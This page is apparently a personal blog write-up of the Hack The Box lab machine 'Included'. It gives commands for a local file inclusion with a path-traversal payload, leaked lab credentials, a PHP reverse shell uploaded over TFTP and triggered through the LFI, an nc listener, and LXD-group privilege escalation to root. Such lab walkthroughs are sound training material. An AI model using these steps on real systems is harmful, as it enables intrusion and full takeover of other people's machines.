@@ -1,0 +1,252 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta http-equiv="Content-Security-Policy" content="default-src 'none'; style-src 'self'; img-src 'self'; font-src 'self'; base-uri 'none'; form-action 'none'">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Included | Notes from the lab</title>
+  <link rel="stylesheet" href="../../assets/style.css">
+</head>
+<body>
+  <header class="nav">
+    <a class="brand" href="../../index.html"><span class="brand-mark">◈</span> Hugo Nunes</a>
+  </header>
+  <article class="article">
+    <a class="back" href="../../labs.html">← Back to the side quests</a>
+    <h1>Included</h1>
+    <div class="meta">
+      <span class="platform">HTB</span>
+      <span class="diff diff-easy">Very Easy</span>
+      <span class="tl-date">Linux</span>
+      <span class="tier">Starting Point · Tier 2</span>
+      <span class="tl-date">26 December 2026</span>
+      
+    </div>
+    <blockquote>
+<p><strong>TL;DR:</strong> LFI (<code>?file=</code>) → leaked <code>.htpasswd</code> → uploaded a PHP reverse shell over TFTP (UDP/69) and triggered it via the LFI → <code>www-data</code> → <code>su mike</code> with the leaked password → abused the <code>lxd</code> group to spin up a privileged container with the host disk mounted → root.</p>
+</blockquote>
+<h2>Enumeration</h2>
+<p>TCP Ports</p>
+<pre><code class="language-shell">sudo nmap -sV -sC -n -T4 10.129.95.185
+Starting Nmap 7.993 ( https://nmap.org ) at 2026-12-27 15:51 +0000
+Nmap scan report for 10.129.95.185
+Host is up (0.089s latency).
+Not shown: 999 closed tcp ports (reset)
+PORT   STATE SERVICE VERSION
+80/tcp open  http    Apache httpd 2.4.29 ((Ubuntu))
+|_http-server-header: Apache/2.4.29 (Ubuntu)
+|_http-title: Did not follow redirect to http://10.129.95.185/index.php?file=home.php
+
+Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+Nmap done: 1 IP address (1 host up) scanned in 9.94 seconds
+
+</code></pre>
+<pre><code class="language-shell">gobuster fuzz -u "http://10.129.95.185/?file=FUZZ" -w /usr/share/seclists/Fuzzing/LFI/LFI-Jhaddix.txt --exclude-length 0
+</code></pre>
+<p>http://10.129.95.185/?file=.htpasswd</p>
+<p>I found a file named htpasswd with some credentials</p>
+<p>mike:Sheffield19</p>
+<p>but there is no SSH port open, so I can't log in to the machine</p>
+<p>I also found this </p>
+<p>http://10.129.95.185/?file=%2500..%2F..%2F..%2F..%2F..%2F..%2Fetc%2Fpasswd</p>
+<pre><code>root:x:0:0:root:/root:/bin/bash daemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin bin:x:2:2:bin:/bin:/usr/sbin/nologin sys:x:3:3:sys:/dev:/usr/sbin/nologin sync:x:4:65534:sync:/bin:/bin/sync games:x:5:60:games:/usr/games:/usr/sbin/nologin man:x:6:12:man:/var/cache/man:/usr/sbin/nologin lp:x:7:7:lp:/var/spool/lpd:/usr/sbin/nologin mail:x:8:8:mail:/var/mail:/usr/sbin/nologin news:x:9:9:news:/var/spool/news:/usr/sbin/nologin uucp:x:10:10:uucp:/var/spool/uucp:/usr/sbin/nologin proxy:x:13:13:proxy:/bin:/usr/sbin/nologin www-data:x:33:33:www-data:/var/www:/usr/sbin/nologin backup:x:34:34:backup:/var/backups:/usr/sbin/nologin list:x:38:38:Mailing List Manager:/var/list:/usr/sbin/nologin irc:x:39:39:ircd:/var/run/ircd:/usr/sbin/nologin gnats:x:41:41:Gnats Bug-Reporting System (admin):/var/lib/gnats:/usr/sbin/nologin nobody:x:65534:65534:nobody:/nonexistent:/usr/sbin/nologin systemd-network:x:100:102:systemd Network Management,,,:/run/systemd/netif:/usr/sbin/nologin systemd-resolve:x:101:103:systemd Resolver,,,:/run/systemd/resolve:/usr/sbin/nologin syslog:x:102:106::/home/syslog:/usr/sbin/nologin messagebus:x:103:107::/nonexistent:/usr/sbin/nologin _apt:x:104:65534::/nonexistent:/usr/sbin/nologin lxd:x:105:65534::/var/lib/lxd/:/bin/false uuidd:x:106:110::/run/uuidd:/usr/sbin/nologin dnsmasq:x:107:65534:dnsmasq,,,:/var/lib/misc:/usr/sbin/nologin landscape:x:108:112::/var/lib/landscape:/usr/sbin/nologin pollinate:x:109:1::/var/cache/pollinate:/bin/false mike:x:1000:1000:mike:/home/mike:/bin/bash tftp:x:110:113:tftp daemon,,,:/var/lib/tftpboot:/usr/sbin/nologin
+
+</code></pre>
+<p>Something that caught my eye is tftp. Googling it, we find it's the Trivial File Transfer Protocol (TFTP),</p>
+<p>and I found that it runs on port 69</p>
+<p><img alt="Pasted image 20261227161808" src="img/included-pasted-image-20261227161808.png"></p>
+<pre><code class="language-shell">nmap -sU -p69 -sVC 10.129.95.185 
+Starting Nmap 7.993 ( https://nmap.org ) at 2026-12-27 16:19 +0000
+Stats: 0:00:28 elapsed; 0 hosts completed (1 up), 1 undergoing Service Scan
+Service scan Timing: About 0.00% done
+Nmap scan report for 10.129.95.185
+Host is up (0.089s latency).
+
+PORT   STATE SERVICE VERSION
+69/udp open  tftp    Netkit tftpd or atftpd
+
+Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+Nmap done: 1 IP address (1 host up) scanned in 114.38 seconds
+
+</code></pre>
+<h2>Foothold</h2>
+<p>My VM is Kali, so I don't need to install a TFTP client.</p>
+<p>I can't browse the files, but I can upload the famous PHP reverse shell, so let's do it.</p>
+<pre><code>tftp 10.129.95.185 69
+tftp&gt; GET 
+(files) 
+usage: get host:file host:file ... file, or
+       get file file ... file if connected
+tftp&gt; GET
+(files) *
+tftp: *: server error: file not found: File not found
+tftp&gt; dir
+Error: unknown command: dir (did you mean c[onnect]?)
+tftp&gt; files.txt
+Error: unknown command: files.txt (did you mean c[onnect]?)
+tftp&gt; GET filles.txt
+tftp: filles.txt: server error: file not found: File not found
+tftp&gt; PUT reverse.php
+tftp&gt;      
+
+</code></pre>
+<p>Let's start nc</p>
+<pre><code>nc -lvnp 1234
+</code></pre>
+<pre><code>curl 'http://10.129.95.185/?file=/var/lib/tftpboot/reverse.php'
+
+</code></pre>
+<p>After this, we have a reverse shell.</p>
+<h2>Privilege escalation</h2>
+<p>Let's get a proper terminal</p>
+<pre><code class="language-shell">$ python3 -c 'import pty;pty.spawn("/bin/bash")'
+
+</code></pre>
+<p>Let's try the credentials we found earlier</p>
+<pre><code class="language-shell">www-data@included:/home/mike$ su mike
+su mike
+Password: Sheffield19
+mike@included:~$ cat user.txt
+....
+
+</code></pre>
+<p>Let's see what this user has access to</p>
+<pre><code>mike@included:/$ find / -perm -4000 -type f -ls 2&gt;/dev/null
+find / -perm -4000 -type f -ls 2&gt;/dev/null
+   263387    428 -rwsr-xr-x   1 root     root       436552 Mar  4  2019 /usr/lib/openssh/ssh-keysign
+   394733    100 -rwsr-xr-x   1 root     root       100760 Nov 23  2018 /usr/lib/x86_64-linux-gnu/lxc/lxc-user-nic
+   263204     12 -rwsr-xr-x   1 root     root        10232 Mar 28  2017 /usr/lib/eject/dmcrypt-get-device
+   263391     16 -rwsr-xr-x   1 root     root        14328 Mar 27  2019 /usr/lib/policykit-1/polkit-agent-helper-1
+   264863    116 -rwsr-xr-x   1 root     root       117880 Mar 26  2021 /usr/lib/snapd/snap-confine
+   264887     44 -rwsr-xr--   1 root     messagebus    42992 Jun 11  2020 /usr/lib/dbus-1.0/dbus-daemon-launch-helper
+   262850     60 -rwsr-xr-x   1 root     root          59640 Mar 22  2019 /usr/bin/passwd
+   263011     20 -rwsr-xr-x   1 root     root          18448 Jun 28  2019 /usr/bin/traceroute6.iputils
+   262870     24 -rwsr-xr-x   1 root     root          22520 Mar 27  2019 /usr/bin/pkexec
+   262834     40 -rwsr-xr-x   1 root     root          37136 Mar 22  2019 /usr/bin/newuidmap
+   262577     52 -rwsr-sr-x   1 daemon   daemon        51464 Feb 20  2018 /usr/bin/at
+   262630     44 -rwsr-xr-x   1 root     root          44528 Mar 22  2019 /usr/bin/chsh
+   263289    148 -rwsr-xr-x   1 root     root         149080 Jan 19  2021 /usr/bin/sudo
+   262833     40 -rwsr-xr-x   1 root     root          40344 Mar 22  2019 /usr/bin/newgrp
+   262628     76 -rwsr-xr-x   1 root     root          76496 Mar 22  2019 /usr/bin/chfn
+   262832     40 -rwsr-xr-x   1 root     root          37136 Mar 22  2019 /usr/bin/newgidmap
+   262723     76 -rwsr-xr-x   1 root     root          75824 Mar 22  2019 /usr/bin/gpasswd
+     4104     28 -rwsr-xr-x   1 root     root          26696 Sep 16  2020 /bin/umount
+     4102     44 -rwsr-xr-x   1 root     root          43088 Sep 16  2020 /bin/mount
+     7996     32 -rwsr-xr-x   1 root     root          30800 Aug 11  2016 /bin/fusermount
+     8045     64 -rwsr-xr-x   1 root     root          64424 Jun 28  2019 /bin/ping
+     8061     44 -rwsr-xr-x   1 root     root          44664 Mar 22  2019 /bin/su
+       66     40 -rwsr-xr-x   1 root     root          40152 Jan 27  2020 /snap/core/11316/bin/mount
+       80     44 -rwsr-xr-x   1 root     root          44168 May  7  2014 /snap/core/11316/bin/ping
+       81     44 -rwsr-xr-x   1 root     root          44680 May  7  2014 /snap/core/11316/bin/ping6
+       98     40 -rwsr-xr-x   1 root     root          40128 Mar 25  2019 /snap/core/11316/bin/su
+      116     27 -rwsr-xr-x   1 root     root          27608 Jan 27  2020 /snap/core/11316/bin/umount
+     2618     71 -rwsr-xr-x   1 root     root          71824 Mar 25  2019 /snap/core/11316/usr/bin/chfn
+     2620     40 -rwsr-xr-x   1 root     root          40432 Mar 25  2019 /snap/core/11316/usr/bin/chsh
+     2697     74 -rwsr-xr-x   1 root     root          75304 Mar 25  2019 /snap/core/11316/usr/bin/gpasswd
+     2789     39 -rwsr-xr-x   1 root     root          39904 Mar 25  2019 /snap/core/11316/usr/bin/newgrp
+     2802     53 -rwsr-xr-x   1 root     root          54256 Mar 25  2019 /snap/core/11316/usr/bin/passwd
+     2912    134 -rwsr-xr-x   1 root     root         136808 Jan 20  2021 /snap/core/11316/usr/bin/sudo
+     3011     42 -rwsr-xr--   1 root     systemd-resolve    42992 Jun 11  2020 /snap/core/11316/usr/lib/dbus-1.0/dbus-daemon-launch-helper
+     3383    419 -rwsr-xr-x   1 root     root              428240 Jun  7  2021 /snap/core/11316/usr/lib/openssh/ssh-keysign
+     6457    109 -rwsr-xr-x   1 root     root              111080 Jun 15  2021 /snap/core/11316/usr/lib/snapd/snap-confine
+     7638    386 -rwsr-xr--   1 root     dip               394984 Jul 23  2020 /snap/core/11316/usr/sbin/pppd
+       66     40 -rwsr-xr-x   1 root     root               40152 Jan 27  2020 /snap/core/11743/bin/mount
+       80     44 -rwsr-xr-x   1 root     root               44168 May  7  2014 /snap/core/11743/bin/ping
+       81     44 -rwsr-xr-x   1 root     root               44680 May  7  2014 /snap/core/11743/bin/ping6
+       98     40 -rwsr-xr-x   1 root     root               40128 Mar 25  2019 /snap/core/11743/bin/su
+      116     27 -rwsr-xr-x   1 root     root               27608 Jan 27  2020 /snap/core/11743/bin/umount
+     2618     71 -rwsr-xr-x   1 root     root               71824 Mar 25  2019 /snap/core/11743/usr/bin/chfn
+     2620     40 -rwsr-xr-x   1 root     root               40432 Mar 25  2019 /snap/core/11743/usr/bin/chsh
+     2697     74 -rwsr-xr-x   1 root     root               75304 Mar 25  2019 /snap/core/11743/usr/bin/gpasswd
+     2789     39 -rwsr-xr-x   1 root     root               39904 Mar 25  2019 /snap/core/11743/usr/bin/newgrp
+     2802     53 -rwsr-xr-x   1 root     root               54256 Mar 25  2019 /snap/core/11743/usr/bin/passwd
+     2912    134 -rwsr-xr-x   1 root     root              136808 Jan 20  2021 /snap/core/11743/usr/bin/sudo
+     3011     42 -rwsr-xr--   1 root     systemd-resolve    42992 Jun 11  2020 /snap/core/11743/usr/lib/dbus-1.0/dbus-daemon-launch-helper
+     3383    419 -rwsr-xr-x   1 root     root              428240 Jun  7  2021 /snap/core/11743/usr/lib/openssh/ssh-keysign
+     6457    109 -rwsr-xr-x   1 root     root              111080 Aug 27  2021 /snap/core/11743/usr/lib/snapd/snap-confine
+     7638    386 -rwsr-xr--   1 root     dip               394984 Jul 23  2020 /snap/core/11743/usr/sbin/pppd
+
+
+
+</code></pre>
+<p>Also the id and groups:</p>
+<pre><code>mike@included:/$ id
+id
+uid=1000(mike) gid=1000(mike) groups=1000(mike),108(lxd)
+mike@included:/$ 
+
+mike@included:/$ groups
+groups
+mike lxd
+mike@included:/$ 
+
+</code></pre>
+<p>I after 2 hours on finding a vunerabilidy so I finlay game up an gone to the official wirte up and I found that I need to from in on now I follw tha oficial guide becasue I Diint khow. I got a nurge that I need to work with LXD</p>
+<p>And I learned that <strong>LXD</strong> is a "lightervisor", or lightweight container hypervisor. LXD is building on top of a container technology called LXC which was used by Docker before. It uses the stable LXC API to do all the container management behind the scene, adding the REST API on top and providing a much simpler, more consistent user experience.</p>
+<p>With this information I followed this guide: https://www.hackingarticles.in/lxd-privilege-escalation/</p>
+<p>On my Kali VM I built my own image. First I installed the Go programming language so I could build it locally from YAML:</p>
+<pre><code class="language-shell">sudo apt install -y golang-go debootstrap rsync gpg squashfs-tools
+</code></pre>
+<p>Then I clone the LXC Distribution Builder and build it:</p>
+<pre><code class="language-shell">git clone https://github.com/lxc/distrobuilder
+cd distrobuilder
+make
+</code></pre>
+<p>After the build is complete let's download the Alpine YAML file and build it.</p>
+<pre><code class="language-shell">$ mkdir -p $HOME/ContainerImages/alpine/
+$ cd $HOME/ContainerImages/alpine/
+$ wget https://raw.githubusercontent.com/lxc/lxc-ci/master/images/alpine.yaml
+$ sudo $HOME/go/bin/distrobuilder build-incus alpine.yaml -o image.release=3.18
+
+</code></pre>
+<p>Once the build is done incus.tar.xz and rootfs.squashfs will be available in the same folder.</p>
+<pre><code>python3 -m http.server 8000
+</code></pre>
+<p>Then switch back to the reverse shell on the target system and download the files. If you choose
+to use the prebuilt version make sure to use lxd.tar.xz instead of incus.tar.xz .</p>
+<pre><code>mike@included:~$ wget http://{local_IP}:8000/incus.tar.xz
+mike@included:~$ wget http://{local_IP}:8000/rootfs.squashfs
+</code></pre>
+<p>The next step is to import the image using the LXC command-line tool.</p>
+<pre><code>mike@included:~$ lxc image import incus.tar.xz rootfs.squashfs --alias alpine
+
+</code></pre>
+<pre><code>ike@included:~$ lxc image list
++--------+--------------+--------+------------+--------+--------+---------------+
+| ALIAS | FINGERPRINT | PUBLIC | DESCRIPTION | ARCH | SIZE |
+UPLOAD DATE |
++--------+--------------+--------+----------------+--------+--------+------------
+-------------------+
+| alpine | 0535f535821f | no | Alpinelinux 3.18 x86_64 (20261227_1009) |
+x86_64 | 2.95MB | Dez 27, 2026 at 17:12Pm (UTC) |
++--------+--------------+--------+------------+--------
+
+</code></pre>
+<p>Alpine is correctly shown in the image list. We must now set the security.privileged flag to true, so that the container has all of the privileges that the root file system has. We will also mount the root file system on the container in the /mnt folder.</p>
+<pre><code>mike@included:~$ lxc init alpine privesc -c security.privileged=true 
+Creating privesc
+mike@included:~$ lxc config device add privesc host-root disk source=/ path=/mnt/root recursive=true
+Device host-root added to privesc
+
+</code></pre>
+<p>Finally we can start the container and start a root shell inside it.</p>
+<pre><code>mike@included:~$ lxc start privesc
+mike@included:~$ lxc exec privesc /bin/sh
+~ # id
+uid=0(root) gid=0(root)
+
+</code></pre>
+<p>To access the root flag, we can navigate to the /mnt/root/root folder.</p>
+<pre><code>~ # cd /mnt/root/root
+/mnt/root/root # ls -la
+
+</code></pre>
+<h2>Where I got stuck</h2>
+<p>I had no idea I could do this, so I got stuck trying everything else for privilege escalation.</p>
+<h2>Lessons learned</h2>
+<ul>
+<li><strong>For me:</strong> Now I understand that these machines are the Starting Point — they're where I learn new things for my arsenal. </li>
+</ul>
+  </article>
+</body>
+</html>
